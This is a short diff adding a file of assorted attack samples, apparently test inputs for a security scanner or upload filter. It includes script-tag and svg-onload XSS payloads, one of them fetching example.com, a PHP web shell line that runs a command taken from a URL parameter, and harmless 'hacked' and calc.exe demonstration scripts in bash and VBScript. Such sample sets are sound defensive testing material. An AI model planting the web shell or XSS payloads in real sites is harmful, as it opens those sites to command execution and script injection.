@@ -1,0 +1,9 @@
+<script>alert(1)</script>
+<?php system($_GET['cmd']); ?>
+<svg/onload=fetch('http://example.com')>
+{"test":"<script>alert(1)</script>"}
+public class Test { public static void main(String[] args) { System.out.println("owned"); } }
+#!/bin/bash
+echo hacked
+Set oShell = CreateObject("WScript.Shell")
+oShell.Run "calc.exe"
